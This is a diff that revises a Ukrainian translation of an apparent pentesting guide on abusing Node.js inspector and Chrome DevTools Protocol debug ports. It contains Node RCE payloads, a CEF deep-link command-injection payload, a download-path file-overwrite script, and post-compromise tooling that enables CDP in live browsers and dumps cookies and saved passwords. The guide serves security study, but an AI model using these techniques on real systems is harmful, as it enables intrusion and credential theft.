@@ -1,19 +1,19 @@
-# Зловживання налагодженням Node inspector/CEF
+# <span class="translation-source-anchor" id="node-inspectorcef-debug-abuse"></span>Зловживання інспектором Node/налагодженням CEF
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Історичні практичні приклади включають покроковий розбір Multimaster і атаку на налагоджувач Visual Studio Code CVE-2019-1414; використовуйте їх як контекст для конкретних версій, а не вважайте, що в кожній сучасній цілі на Electron або Chromium доступні ті самі примітиви.<sup>[[1]](#references)[[3]](#references)</sup>
+Серед практичних прикладів із минулого — покроковий посібник Multimaster і атака на налагоджувач Visual Studio Code CVE-2019-1414; використовуйте їх як контекст для конкретних версій, а не припускайте, що кожна актуальна ціль на Electron або Chromium має ті самі можливості.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Основна інформація
+## <span class="translation-source-anchor" id="basic-information"></span>Основна інформація
 
-[З документації](https://nodejs.org/learn/getting-started/debugging): якщо запустити процес Node.js із параметром `--inspect`, він почне очікувати на підключення клієнта для налагодження. **За замовчуванням** він слухатиме на адресі хоста та порту **`127.0.0.1:9229`**. Кожному процесу також призначається **унікальний** **UUID**.<sup>[[4]](#references)</sup>
+[З документації](https://nodejs.org/learn/getting-started/debugging): під час запуску з перемикачем `--inspect` процес Node.js очікує на підключення клієнта налагодження. За **замовчуванням** він очікує на підключення за адресою хоста й портом **`127.0.0.1:9229`**. Кожному процесу також призначається **унікальний** **UUID**.<sup>[[4]](#references)</sup>
 
-Щоб підключитися, клієнти Inspector мають знати й вказати адресу хоста, порт і UUID. Повна URL-адреса матиме такий вигляд: `ws://127.0.0.1:9229/0f2c936f-b1cd-4ac9-aab3-f63b0f33d55e`.<sup>[[4]](#references)</sup>
+Щоб підключитися, клієнти інспектора мають знати й указати адресу хоста, порт і UUID. Повна URL-адреса матиме приблизно такий вигляд: `ws://127.0.0.1:9229/0f2c936f-b1cd-4ac9-aab3-f63b0f33d55e`.<sup>[[4]](#references)</sup>
 
 > [!WARNING]
-> Оскільки **налагоджувач має повний доступ до середовища виконання Node.js**, зловмисник, який може підключитися до цього порту, може отримати змогу виконувати довільний код від імені процесу Node.js (**потенційне підвищення привілеїв**).<sup>[[4]](#references)</sup>
+> Оскільки **налагоджувач має повний доступ до середовища виконання Node.js**, зловмисник, який може підключитися до цього порту, може виконувати довільний код від імені процесу Node.js (**потенційне підвищення привілеїв**).<sup>[[4]](#references)</sup>
 
-Запустити Inspector можна кількома способами:<sup>[[4]](#references)</sup>
+Інспектор можна запустити кількома способами:<sup>[[4]](#references)</sup>
 
 ```bash
 node --inspect app.js #Will run the inspector in port 9229
@@ -26,24 +26,24 @@ node --inspect --inspect-port=0 app.js #Will run the inspector in a random port
 # Note that using "--inspect-port" without "--inspect" or "--inspect-brk" won't run the inspector
 ```
 
-Коли ви запускаєте процес, який налагоджується, з’явиться щось на кшталт:<sup>[[4]](#references)</sup>
+Після запуску процесу з інспектором з’явиться щось на кшталт такого:<sup>[[4]](#references)</sup>
 
 ```
 Debugger ending on ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d
 For help, see: https://nodejs.org/en/docs/inspector
 ```
 
-Процеси на основі **CEF** (**Chromium Embedded Framework**) можуть відкривати налагоджувач за допомогою `--remote-debugging-port=9222`. Це відкриває доступ до браузера через [**Chrome DevTools Protocol**](https://chromedevtools.github.io/devtools-protocol/), а не через інспектор Node.js, тому корисні навантаження на основі `process` у Node.js за замовчуванням не підходять.<sup>[[2]](#references)[[5]](#references)</sup>
+Процеси на основі **CEF** (**Chromium Embedded Framework**) можуть відкривати налагоджувач за допомогою `--remote-debugging-port=9222`. У цьому разі доступ до браузера надається через [**протокол Chrome DevTools**](https://chromedevtools.github.io/devtools-protocol/), а не через інспектор Node.js, тому корисне навантаження, що використовує `process` Node.js, за замовчуванням непридатне.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Коли ви запускаєте браузер у режимі налагодження, з’явиться щось на кшталт цього:<sup>[[2]](#references)[[5]](#references)</sup>
+Після запуску браузера з налагодженням з’явиться щось на кшталт такого:<sup>[[2]](#references)[[5]](#references)</sup>
 
 ```
 DevTools listening on ws://127.0.0.1:9222/devtools/browser/7d7aa9d9-7c61-4114-b4c6-fcf5c35b4369
 ```
 
-### Перелік і керування кінцевою точкою CDP
+### <span class="translation-source-anchor" id="enumerating-and-driving-a-cdp-endpoint"></span>Виявлення кінцевої точки CDP і керування нею
 
-HTTP-ендпоїнти виявлення розрізняють WebSocket браузера та WebSocket окремих цілей (вкладка, worker, розширення тощо). Запитуйте `/json/version`, щоб отримати кінцеву точку браузера, а `/json/list` — щоб отримати цілі; значення `webSocketDebuggerUrl` у відповіді можна використовувати для безпосереднього керування через повідомлення, подібні до JSON-RPC, у CDP.<sup>[[5]](#references)</sup>
+Кінцеві точки виявлення HTTP розрізняють WebSocket **браузера** та WebSocket окремих **цілей** (вкладок, воркерів, розширень тощо). Для отримання кінцевої точки браузера виконайте запит до `/json/version`, а для отримання цілей — до `/json/list`; потім можна напряму керувати значеннями `webSocketDebuggerUrl`, що повертаються, за допомогою повідомлень, подібних до JSON-RPC, у CDP.<sup>[[5]](#references)</sup>
 
 ```bash
 # Browser metadata and browser-level WebSocket
@@ -57,23 +57,23 @@ BROWSER_WS=$(curl -s http://127.0.0.1:9222/json/version | jq -r .webSocketDebugg
 PAGE_WS=$(curl -s http://127.0.0.1:9222/json/list | jq -r '[.[] | select(.type=="page")][0].webSocketDebuggerUrl')
 ```
 
-Наприклад, підключіться за допомогою `websocat "$BROWSER_WS"` і надішліть `{"id":1,"method":"Target.getTargets"}` або `{"id":2,"method":"Storage.getCookies"}`. Для цілі сторінки (`websocat "$PAGE_WS"`) `Runtime.evaluate` виконується в цьому рендерері, а `Page.captureScreenshot` повертає скриншот у кодуванні base64. `document.cookie` не може показати cookies з атрибутом `HttpOnly`, тоді як `Storage.getCookies` запитує сховище cookies браузера.<sup>[[5]](#references)</sup>
+Наприклад, підключіться за допомогою `websocat "$BROWSER_WS"` і надішліть `{"id":1,"method":"Target.getTargets"}` або `{"id":2,"method":"Storage.getCookies"}`. Для цілі-сторінки (`websocat "$PAGE_WS"`) метод `Runtime.evaluate` виконується в її рендерері, а `Page.captureScreenshot` повертає знімок екрана в кодуванні base64. `document.cookie` не може показати файли cookie з прапорцем `HttpOnly`, тоді як `Storage.getCookies` запитує сховище файлів cookie браузера.<sup>[[5]](#references)</sup>
 
 ```json
 {"id":3,"method":"Runtime.evaluate","params":{"expression":"({url:location.href,title:document.title,cookie:document.cookie})","returnByValue":true}}
 {"id":4,"method":"Page.captureScreenshot","params":{"format":"png"}}
 ```
 
-### Браузери, WebSockets і same-origin policy <a href="#browsers-websockets-and-same-origin-policy" id="browsers-websockets-and-same-origin-policy"></a>
+### Браузери, WebSocket і політика одного джерела <a href="#browsers-websockets-and-same-origin-policy" id="browsers-websockets-and-same-origin-policy"></a>
 
-Вебсайти, відкриті у веббраузері, можуть надсилати запити WebSocket і HTTP відповідно до моделі безпеки браузера. **Початкове HTTP-з’єднання** необхідне, щоб **отримати унікальний ідентифікатор сеансу debugger**. **Same-origin policy** **не дозволяє** вебсайтам встановлювати **це HTTP-з’єднання**. Для додаткового захисту від [**DNS rebinding attacks**](https://en.wikipedia.org/wiki/DNS_rebinding)**,** Node.js перевіряє, чи в заголовках **'Host'** для з’єднання вказано **IP-адресу** або саме **`localhost`**.<sup>[[4]](#references)</sup>
+Відкриті в браузері вебсайти можуть надсилати запити WebSocket і HTTP відповідно до моделі безпеки браузера. Необхідне **початкове HTTP-з’єднання** , щоб **отримати унікальний ідентифікатор сеансу налагодження**. **Політика одного джерела** **не дозволяє** вебсайтам установлювати **це HTTP-з’єднання**. Для додаткового захисту від [**атак із повторним прив’язуванням DNS**](https://en.wikipedia.org/wiki/DNS_rebinding)**,** Node.js перевіряє, що в заголовках **'Host'** для з’єднання вказано або **IP-адресу** , або **`localhost`** саме в такому вигляді.<sup>[[4]](#references)</sup>
 
 > [!TIP]
-> Цей **захід безпеки запобігає використанню inspector** для запуску коду **лише надсиланням HTTP-запиту** (що можна було б зробити, використавши вразливість SSRF).<sup>[[4]](#references)</sup>
+> Цей **захід безпеки запобігає використанню інспектора для запуску коду** шляхом **простого надсилання HTTP-запиту** (що можна було б зробити, скориставшись вразливістю SSRF).<sup>[[4]](#references)</sup>
 
-### Запуск inspector у запущених процесах
+### <span class="translation-source-anchor" id="starting-inspector-in-running-processes"></span>Запуск інспектора в запущених процесах
 
-Ви можете надіслати сигнал **SIGUSR1** запущеному процесу nodejs, щоб він **запустив inspector** на стандартному порту. Однак зауважте, що для цього потрібні достатні привілеї. Це може надати вам **привілейований доступ до інформації всередині процесу**, але не є прямим підвищенням привілеїв.<sup>[[4]](#references)</sup>
+Можна надіслати **сигнал SIGUSR1** запущеному процесу Node.js, щоб змусити його **запустити інспектор** на порту за замовчуванням. Однак зауважте, що для цього потрібні достатні привілеї, тож це може надати вам **привілейований доступ до інформації всередині процесу** , але не пряме підвищення привілеїв.<sup>[[4]](#references)</sup>
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -81,15 +81,15 @@ kill -s SIGUSR1 <nodejs-ps>
 ```
 
 > [!TIP]
-> Це корисно в контейнерах, оскільки **зупинити процес і запустити новий** з `--inspect` **неможливо**: **контейнер** буде **зупинено** разом із процесом.<sup>[[6]](#references)</sup>
+> Це корисно в контейнерах, оскільки **зупинити процес і запустити новий** із параметром `--inspect` — **не варіант** , адже **контейнер** буде **завершено** разом із процесом.<sup>[[6]](#references)</sup>
 
-### Підключення до inspector/debugger
+### <span class="translation-source-anchor" id="connect-to-inspectordebugger"></span>Підключення до інспектора/налагоджувача
 
-Щоб підключитися до браузера на базі **Chromium**, можна відкрити URL `chrome://inspect` або `edge://inspect` для Chrome або Edge відповідно. Натиснувши кнопку Configure, переконайтеся, що **цільовий хост і порт** указано правильно. На зображенні показано приклад Remote Code Execution (RCE):<sup>[[2]](#references)[[4]](#references)</sup>
+Щоб підключитися до **браузера на базі Chromium**, можна перейти за URL-адресою `chrome://inspect` або `edge://inspect` у Chrome чи Edge відповідно. Натиснувши кнопку «Налаштувати», слід переконатися, що **цільовий хост і порт** указано правильно. На зображенні показано приклад віддаленого виконання коду (RCE):<sup>[[2]](#references)[[4]](#references)</sup>
 
-![Після цього з’явиться URL для доступу до debugger, наприклад ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d — Підключення до inspector/debugger: щоб підключитися до браузера на базі Chromium, ...](<../../images/image (674).png>)
+![Після цього з’явиться URL-адреса для доступу до налагоджувача, наприклад ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d — підключення до інспектора/налагоджувача: щоб підключитися до браузера на базі Chromium,...](<../../images/image (674).png>)
 
-За допомогою **командного рядка** можна підключитися до debugger/inspector:<sup>[[2]](#references)[[4]](#references)</sup>
+За допомогою **командного рядка** можна підключитися до налагоджувача/інспектора так:<sup>[[2]](#references)[[4]](#references)</sup>
 
 ```bash
 node inspect <ip>:<port>
@@ -110,14 +110,14 @@ debug> exec("process.mainModule.require('child_process').exec('/Applications/iTe
 ```
 
 > [!TIP]
-> Зверніть увагу: **експлойти NodeJS RCE не працюватимуть**, якщо підключитися до браузера через [**Chrome DevTools Protocol**](https://chromedevtools.github.io/devtools-protocol/) (потрібно перевірити API, щоб знайти цікаві способи його використання).<sup>[[2]](#references)[[5]](#references)</sup>
+> Зауважте, що **експлойти RCE для Node.js не спрацюють** , якщо підключитися до браузера через [**протокол Chrome DevTools**](https://chromedevtools.github.io/devtools-protocol/) (потрібно переглянути API, щоб знайти цікаві можливості для використання цього протоколу).<sup>[[2]](#references)[[5]](#references)</sup>
 
-## RCE у налагоджувачі/інспекторі NodeJS
+## <span class="translation-source-anchor" id="rce-in-nodejs-debuggerinspector"></span>RCE в налагоджувачі/інспекторі Node.js
 
 > [!TIP]
-> Якщо ви шукаєте, як отримати [**RCE через XSS в Electron, перегляньте цю сторінку.**](../../desktop-application-security/electron-desktop-apps/index.html)
+> Якщо ви шукали спосіб отримати [**RCE через XSS в Electron, перегляньте цю сторінку.**](../../desktop-application-security/electron-desktop-apps/index.html)
 
-Ось кілька поширених способів отримати **RCE**, якщо ви можете **підключитися** до інспектора Node, наприклад, використовуючи щось на кшталт наведеного нижче (схоже, це **не працюватиме при підключенні через Chrome DevTools Protocol**):<sup>[[2]](#references)</sup>
+Серед поширених способів отримати **RCE** , коли можна **підключитися** до **інспектора** Node.js, — використовувати щось на кшталт наведеного нижче (схоже, це **не спрацює під час підключення через протокол Chrome DevTools**):<sup>[[2]](#references)</sup>
 
 ```javascript
 process.mainModule.require("child_process").exec("calc")
@@ -126,39 +126,39 @@ require("child_process").spawnSync("calc.exe")
 Browser.open(JSON.stringify({ url: "c:\\windows\\system32\\calc.exe" }))
 ```
 
-## Payloads протоколу Chrome DevTools
+## <span class="translation-source-anchor" id="chrome-devtools-protocol-payloads"></span>Корисні дані для протоколу Chrome DevTools
 
-Переглянути API можна тут: [https://chromedevtools.github.io/devtools-protocol/](https://chromedevtools.github.io/devtools-protocol/).<sup>[[5]](#references)</sup>
-У цьому розділі я просто наведу цікаві приклади використання цього протоколу для експлуатації вразливостей.
+Опис API можна переглянути тут: [https://chromedevtools.github.io/devtools-protocol/](https://chromedevtools.github.io/devtools-protocol/).<sup>[[5]](#references)</sup>
+У цьому розділі я просто перелічу цікаві речі, які, на мою думку, використовували для експлуатації цього протоколу.
 
-### Обмеження профілю за замовчуванням у Chrome 136+
+### <span class="translation-source-anchor" id="chrome-136-default-profile-restriction"></span>Обмеження профілю за замовчуванням у Chrome 136+
 
-Починаючи з **Chrome 136**, Chrome ігнорує `--remote-debugging-port` і `--remote-debugging-pipe`, якщо вони використовуються зі **стандартним каталогом даних Chrome**. Цей перемикач потрібно поєднувати з нестандартним `--user-data-dir`, окремий ключ шифрування якого та ізольований стан браузера не дають простій техніці з прапорцями отримати доступ до звичайного профілю користувача з автентифікованими сеансами. Не слід вважати, що це обмеження Chrome поширюється на старіші збірки Chrome, Chrome for Testing, застосунки Electron/CEF або інші похідні від Chromium без додаткової перевірки.<sup>[[14]](#references)</sup>
+Починаючи з **Chrome 136**, Chrome ігнорує параметри `--remote-debugging-port` і `--remote-debugging-pipe`, якщо вони вказують на **каталог даних Chrome за замовчуванням**. Цей параметр потрібно використовувати разом із нестандартним `--user-data-dir`. Окремий ключ шифрування та ізольований стан браузера в такому каталозі не дають простому способу з прапорцями розкрити звичайний автентифікований профіль користувача. Не слід вважати, що це обмеження, специфічне для Chrome, поширюється на старіші збірки Chrome, Chrome for Testing, програми на Electron/CEF або інші похідні від Chromium без попередньої перевірки.<sup>[[14]](#references)</sup>
 
 ```bash
 # Valid current-Chrome debugging setup, but this is a new isolated profile
 google-chrome --remote-debugging-port=9222 --user-data-dir=/tmp/chrome-cdp-lab
 ```
 
-Отже, сам факт, що поточний процес Chrome запущено лише з параметром `--remote-debugging-port`, **не доводить**, що CDP став активним. Перевірте наявність listener і `/json/version`, а також визначте, який саме профіль його використовує.<sup>[[14]](#references)</sup>
+Отже, виявлення запущеного процесу Chrome, у командному рядку якого є лише `--remote-debugging-port`, **не** доводить, що CDP активовано. Перевірте наявність слухача й `/json/version`, а також з’ясуйте, який саме профіль його використовує.<sup>[[14]](#references)</sup>
 
-### Ін’єкція параметрів через Deep Links
+### <span class="translation-source-anchor" id="parameter-injection-via-deep-links"></span>Ін’єкція параметрів через глибокі посилання
 
-У [**CVE-2021-38112**](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/) дослідники Rhino Security виявили, що застосунок на базі CEF **зареєстрував власний UR**I у системі (workspaces://index.html), який отримував повний URI, а потім **запускав застосунок на базі CEF**n із конфігурацією, частково сформованою з цього URI.<sup>[[8]](#references)</sup>
+У дослідженні безпеки [**CVE-2021-38112**](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/) компанія Rhino виявила, що застосунок на базі CEF **зареєстрував у системі власний UR**I (workspaces://index.html) який отримував повний URI, а потім **запускав застосу**нок на базі CEF із конфігурацією, яку частково формували на основі цього URI.<sup>[[8]](#references)</sup>
 
-З’ясувалося, що параметри URI декодувалися з URL-кодування та використовувалися для запуску базового застосунку CEF, що давало змогу користувачу **впровадити** прапорець **`--gpu-launcher`** у **командний рядок** і виконувати довільні дії.<sup>[[8]](#references)</sup>
+Було виявлено, що параметри URI декодувалися з URL-кодування та використовувалися для запуску базового застосунку CEF, що давало змогу користувачеві **впровадити** прапорець **`--gpu-launcher`** у **командний рядок** і виконувати довільні команди.<sup>[[8]](#references)</sup>
 
-Отже, payload на кшталт:
+Отже, корисне навантаження на кшталт:
 
 ```
 workspaces://anything%20--gpu-launcher=%22calc.exe%22@REGISTRATION_CODE
 ```
 
-Виконає calc.exe.<sup>[[8]](#references)</sup>
+Запустить calc.exe.<sup>[[8]](#references)</sup>
 
-### Перезапис файлів
+### <span class="translation-source-anchor" id="overwrite-files"></span>Перезапис файлів
 
-Змініть папку, у якій **зберігатимуться завантажені файли**, і завантажте файл, щоб **перезаписати** часто використовуваний **вихідний код** програми своїм **шкідливим кодом**.<sup>[[5]](#references)[[6]](#references)</sup>
+Змініть папку, у яку **зберігатимуться завантажені файли** , і завантажте файл, щоб **перезаписати** часто використовуваний **вихідний код** застосунку своїм **шкідливим кодом**.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```javascript
 ws = new WebSocket(url) //URL of the chrome devtools service
@@ -174,21 +174,21 @@ ws.send(
 )
 ```
 
-### RCE та ексфільтрація через WebDriver
+### <span class="translation-source-anchor" id="webdriver-rce-and-exfiltration"></span>RCE та викрадення даних через WebDriver
 
-STAR Labs показала, що відкриті сервіси WebDriver/CDP можуть надавати змогу читати довільні файли та виконувати код (RCE); у деяких конфігураціях ланцюжок експлойту можна завершити за допомогою DNS rebinding.<sup>[[9]](#references)</sup>
+STAR Labs продемонструвала, що доступні ззовні служби WebDriver/CDP можуть дозволити читання довільних файлів і віддалене виконання коду (RCE); у деяких конфігураціях ланцюжок експлуатації можна завершити за допомогою DNS-rebinding.<sup>[[9]](#references)</sup>
 
-Сервіс WebDriver у ChromeDriver відрізняється від Chrome DevTools/CDP. Його capability [`goog:chromeOptions.binary`](https://developer.chrome.com/docs/chromedriver/capabilities) задає виконуваний файл браузера, який запускається для нової сесії. Якщо непривілейований користувач може отримати доступ до сервісу ChromeDriver, запущеного від root, і створити сесію, указавши контрольований ним шлях до виконуваного файлу, запуск може перетнути межу привілеїв сервісу. Порожня відповідь `/sessions` не доводить, що створити нові сесії неможливо. Перш ніж робити висновок, що цей шлях придатний до використання, перевірте власника процесу, фактичну доступність слухача, авторизацію сесій, доступ до виконуваного файлу та обмеження середовища; самої назви процесу чи звичного порту недостатньо. [Рекомендації Google з безпеки](https://developer.chrome.com/docs/chromedriver/security-considerations) радять запускати ChromeDriver від непривілейованого облікового запису. Пасивне перерахування не повинно створювати сесію WebDriver.
+Служба WebDriver у ChromeDriver відрізняється від Chrome DevTools/CDP. Можливість [`goog:chromeOptions.binary`](https://developer.chrome.com/docs/chromedriver/capabilities) визначає виконуваний файл браузера, який запускається для нового сеансу. Якщо непривілейований користувач може отримати доступ до служби ChromeDriver, запущеної від імені root, і створити сеанс, указавши власний шлях до виконуваного файлу, такий запуск може перетнути межу привілеїв служби. Порожня відповідь `/sessions` не дає змоги визначити, чи можна створити нові сеанси. Перш ніж робити висновок про можливість використання цього шляху, перевірте власника процесу, фактичну доступність слухача, авторизацію сеансів, доступ до виконуваного файлу та обмеження середовища; самої назви процесу або стандартного порту недостатньо. [У рекомендаціях Google з безпеки](https://developer.chrome.com/docs/chromedriver/security-considerations) зазначено, що ChromeDriver слід запускати від імені непривілейованого облікового запису. Пасивне перерахування не повинно створювати сеанс WebDriver.
 
-Інші історичні випадки, пов’язані з автоматизацією браузера та безпекою Chromium, описані у звіті Counter WebDriver і проблемах Project Zero 773, 1742 та 1944.<sup>[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)</sup>
+Історичні приклади з автоматизацією браузерів і безпекою Chromium наведено в матеріалі Counter про WebDriver та в проблемах Project Zero № 773, 1742 і 1944.<sup>[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)</sup>
 
-### Увімкнення CDP у запущеному процесі Chromium
+### <span class="translation-source-anchor" id="enabling-cdp-inside-a-live-chromium-process"></span>Увімкнення CDP у запущеному процесі Chromium
 
-Обмеження Chrome для профілю за замовчуванням блокує лише активацію через командний рядок. Маючи достатній доступ рівня того самого користувача для керування процесом браузера, оригінальний [**CDP-Enabler**](https://github.com/deathflamingo/CDP-Enabler) і [**CDP-Enable-BOF**](https://github.com/kingofthenops/CDP-Enable-BOF) для Cobalt Strike викликають неекспортовану функцію Chromium `content::DevToolsAgentHost::StartRemoteDebuggingServer` усередині вже запущеного `chrome.exe` або `msedge.exe`. Тому кінцева точка належить реальному профілю та зберігає його вкладки, розширення, файли cookie й автентифікований стан.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
+Обмеження Chrome щодо профілю за замовчуванням блокує лише активацію через командний рядок. Якщо є достатній доступ від імені того самого користувача, щоб керувати процесом браузера, оригінальний [**CDP-Enabler**](https://github.com/deathflamingo/CDP-Enabler) і [**CDP-Enable-BOF**](https://github.com/kingofthenops/CDP-Enable-BOF) для Cobalt Strike викликають невивнесений Chromium метод `content::DevToolsAgentHost::StartRemoteDebuggingServer` усередині вже запущеного `chrome.exe` або `msedge.exe`. Отже, кінцева точка належить до справжнього профілю та зберігає його вкладки, розширення, файли cookie й автентифікований стан.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
 
-Для звичайних процесів x64 Chrome/Edge BOF знаходить вікно браузера та завантажену `chrome.dll`/`msedge.dll`, сканує віддалений PE на наявність сигнатур із масками, виділяє місце для заглушок і блоку контексту, тимчасово підміняє процедуру вікна та виконує фінальний виклик у **потоці інтерфейсу користувача** браузера. Відповідні вхідні дані часу виконання: `StartRemoteDebuggingServer`, `operator new` Chromium, `TCPServerSocketFactory::CreateForHttpServer` і vtable фабрики. Виконання припиняється, якщо хоча б одна обов’язкова сигнатура має неунікальний збіг.<sup>[[15]](#references)[[16]](#references)</sup>
+Для звичайних процесів Chrome/Edge x64 BOF знаходить вікно браузера та завантажену `chrome.dll`/`msedge.dll`, сканує віддалений PE на наявність сигнатур із масками, виділяє заглушки й блок контексту, тимчасово замінює процедуру вікна, і виконує фінальний виклик у **потоці інтерфейсу користувача** браузера. Відповідні вхідні дані середовища виконання: `StartRemoteDebuggingServer`, `operator new` у Chromium, `TCPServerSocketFactory::CreateForHttpServer` і таблиця віртуальних методів фабрики. Виконання припиняється, якщо для будь-якої обов’язкової сигнатури не знайдено рівно один збіг.<sup>[[15]](#references)[[16]](#references)</sup>
 
-BOF приймає режим браузера та необов’язковий порт. Після цього його допоміжний скрипт може перевірити кінцеву точку та зібрати файли cookie; `chrome-iso` — це окремий шлях для обходу межі Windows Process Isolation у Chrome.<sup>[[16]](#references)</sup>
+BOF приймає режим браузера та необов’язковий порт. Після цього допоміжний скрипт може перевірити кінцеву точку й зібрати файли cookie; `chrome-iso` — це окремий шлях для межі ізоляції процесів Windows у Chrome.<sup>[[16]](#references)</sup>
 
 ```text
 cdp-enable chrome
@@ -197,14 +197,14 @@ cdp-enable chrome-iso
 python .\grab_cookies.py --port 9222 --output cookies.json
 ```
 
-Шлях `chrome-iso` використовує лише дескриптори із правами, обмеженими запитом інформації, до ізольованого процесу. Він знаходить встановлений `chrome.dll`, розмір PE-образу якого збігається з розміром образу в запущеному процесі, отримує символи з цього локального образу й використовує диспетчеризацію Chromium `WindowImpl`, синхронний `WM_COPYDATA` та наявний хук User32 у завантаженому образі, щоб звернутися до потоку UI.<sup>[[16]](#references)</sup>
+У шляху `chrome-iso` використовуються лише дескриптори із правами, обмеженими запитами до ізольованого процесу. Він визначає встановлену `chrome.dll`, розмір PE-образу якої відповідає образу в запущеному процесі, і розв’язує символи з цього локального образу, а потім використовує диспетчеризацію Chromium `WindowImpl`, синхронне повідомлення `WM_COPYDATA` і перехоплювач User32 на основі наявного образу, щоб дістатися до потоку інтерфейсу користувача.<sup>[[16]](#references)</sup>
 
 > [!WARNING]
-> Це техніка **маніпуляції процесом браузера після компрометації**, а не обхід автентифікації в мережі. Вона залежить від збірки, оскільки відповідні символи C++ не експортуються й можуть змінитися після оновлення браузера.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
+> Це техніка **маніпуляції процесом браузера після компрометації** , а не обхід мережевої автентифікації. Вона залежить від збірки, оскільки відповідні символи C++ не експортуються й можуть змінитися після оновлення браузера.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
 
-#### Оновлення сигнатур після оновлення браузера
+#### <span class="translation-source-anchor" id="refreshing-signatures-after-browser-updates"></span>Оновлення сигнатур після оновлень браузера
 
-Використовуйте точну версію `chrome.dll` або `msedge.dll`, встановлену на цільовій системі, та відповідний їй PDB. `symchk.exe` з Windows SDK завантажує символи; потім скрипти репозиторію знаходять `StartRemoteDebuggingServer`, визначають входи алокатора й фабрики сокетів або перевіряють усі сигнатури, вбудовані в BOF.<sup>[[16]](#references)[[18]](#references)</sup>
+Використовуйте точну версію `chrome.dll` або `msedge.dll`, установлену на цільовій системі, і відповідний їй PDB. `symchk.exe` з Windows SDK завантажує символи; потім скрипти репозиторію знаходять `StartRemoteDebuggingServer`, визначають вхідні дані алокатора/фабрики сокетів або перевіряють кожну сигнатуру, вбудовану в BOF.<sup>[[16]](#references)[[18]](#references)</sup>
 
 ```powershell
 # Run from a directory containing the exact target DLL
@@ -216,13 +216,13 @@ python .\find_cdp_inputs.py .\chrome.dll 'C:\symbols\...\chrome.dll.pdb'
 python .\find_cdp_inputs.py .\chrome.dll --validate-bof-signatures
 ```
 
-Результат із нульовою або кількома знахідками не можна замінювати довільною адресою. Якщо відомий шаблон `operator new` або `CreateForHttpServer` змінився настільки, що на його основі не вдається створити нову маску, скористайтеся `pe_signature_finder.py` разом із PDB, щоб дослідити цей символ і визначити послідовність байтів, унікальну в цільовому модулі.<sup>[[16]](#references)[[18]](#references)</sup>
+Результат із нулем або кількома збігами не можна замінювати довільною адресою. Якщо відомий шаблон `operator new` або `CreateForHttpServer` змінився настільки, що на його основі неможливо створити нову маску, скористайтеся `pe_signature_finder.py` разом із PDB, щоб дослідити цей символ і визначити послідовність байтів, унікальну для цільового модуля.<sup>[[16]](#references)[[18]](#references)</sup>
 
-#### Вилучення даних з автентифікованого браузера за допомогою CDP Toolkit
+#### <span class="translation-source-anchor" id="authenticated-browser-extraction-with-cdp-toolkit"></span>Отримання даних автентифікованого браузера за допомогою CDP Toolkit
 
-Ця техніка не розшифровує App-Bound Encryption (ABE) офлайн і не усуває прив’язку до пристрою. Натомість вона використовує легітимний браузер як **decryption oracle та проксі для автентифікованої взаємодії**: `Storage.getCookies` запитує в запущеного браузера дані зі сховища cookie, а робочі процеси навігації та screencast залишають запити, сховище, корпоративну автентифікацію та поведінку, прив’язану до пристрою, у межах наявного браузера жертви.<sup>[[17]](#references)[[18]](#references)</sup>
+Ця техніка не розшифровує App-Bound Encryption (ABE) офлайн і не усуває прив’язку до пристрою. Натомість вона використовує легітимний браузер як **оракул розшифрування та проксі для автентифікованої взаємодії**: `Storage.getCookies` запитує файли cookie у сховищі запущеного браузера, тоді як сценарії навігації та запису екрана залишають запити, сховище, корпоративну автентифікацію та поведінку, прив’язану до пристрою, усередині наявного браузера жертви.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Після маршрутизації loopback-слухача CDP через pivot оператора [**CDP Toolkit**](https://github.com/kingofthenops/CDP-toolkit) може перерахувати та зібрати типові артефакти.<sup>[[17]](#references)[[18]](#references)</sup>
+Після перенаправлення локального слухача CDP через проміжний вузол оператора [**CDP Toolkit**](https://github.com/kingofthenops/CDP-toolkit) може перелічити й зібрати типові артефакти.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```powershell
 pip install -e .
@@ -236,19 +236,19 @@ cdptk saved-passwords list --cdp-endpoint http://127.0.0.1:9222
 cdptk extensions list --cdp-endpoint http://127.0.0.1:9222
 ```
 
-`discover`, `tabs list`, `cookies dump` і `tabs screenshot` — це здебільшого обгортки для `/json/version`, списку цілей, `Storage.getCookies` і `Page.captureScreenshot`. Для роботи з історією, закладками, розширеннями та метаданими паролів натомість потрібна тимчасова ціль `chrome://`/`edge://` WebUI: toolkit очікує, поки інтерфейс відобразиться, перевіряє його модель або DOM, збирає результат і закриває ціль.<sup>[[17]](#references)[[18]](#references)</sup>
+`discover`, `tabs list`, `cookies dump` і `tabs screenshot` — це здебільшого обгортки для `/json/version`, списку цілей, `Storage.getCookies` і `Page.captureScreenshot`. Для отримання історії, закладок, розширень і метаданих паролів потрібна тимчасова ціль WebUI `chrome://`/`edge://`: інструментарій чекає, доки відобразиться інтерфейс, перевіряє його модель або DOM, збирає результат і закриває ціль.<sup>[[17]](#references)[[18]](#references)</sup>
 
-`saved-passwords dump` іде далі: відкриває справжнє джерело збереженого входу, фокусує поле облікових даних, вибирає нативну підказку автозаповнення за допомогою подій введення CDP і зчитує заповнені значення. Джерело/порт/шлях мають максимально точно відповідати realm збереженого пароля; видимий режим — надійний варіант за замовчуванням, оскільки спливне вікно підказки є нативним елементом інтерфейсу браузера.<sup>[[17]](#references)[[18]](#references)</sup>
